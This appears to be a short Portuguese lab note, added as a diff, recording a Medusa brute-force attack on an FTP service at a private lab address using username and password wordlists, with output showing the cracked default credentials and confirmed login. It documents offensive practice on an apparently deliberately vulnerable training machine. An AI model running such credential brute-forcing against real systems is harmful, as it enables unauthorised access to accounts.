@@ -1,0 +1,8 @@
+Comando executado:
+medusa -h 192.168.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp -t 4 -f -v 6
+
+Resultado obtido:
+ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
+
+Validação:
+Acesso realizado via cliente FTP utilizando modo passivo (passive) para evitar erro 421 Timeout. Listagem de /home/msfadmin confirmada.
